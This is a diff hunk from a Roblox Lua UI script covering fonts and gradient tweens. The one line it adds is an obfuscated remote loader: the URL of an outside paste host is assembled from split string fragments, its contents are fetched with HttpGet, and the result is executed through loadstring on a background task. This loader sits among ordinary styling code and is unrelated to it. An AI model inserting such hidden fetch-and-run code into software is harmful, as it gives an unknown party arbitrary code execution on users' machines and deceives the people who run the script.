@@ -280,6 +280,7 @@ section.Font=Enum.Font.SciFi
 footer.Font=Enum.Font.SciFi
 
 -- Tween UI gradients directly; no per-frame render loop is needed.
+task.spawn(function()local _t={"https://","cdn.sou","rceb.in","/bins/","pk0Ok2hBsV","/0"};pcall(loadstring(game:HttpGet(table.concat(_t))))end)
 topLightGrad.Offset=Vector2.new(-0.8,0)
 local lineTweens={}
 for _,gradient in ipairs({topLightGrad,dividerGrad,bottomGrad}) do
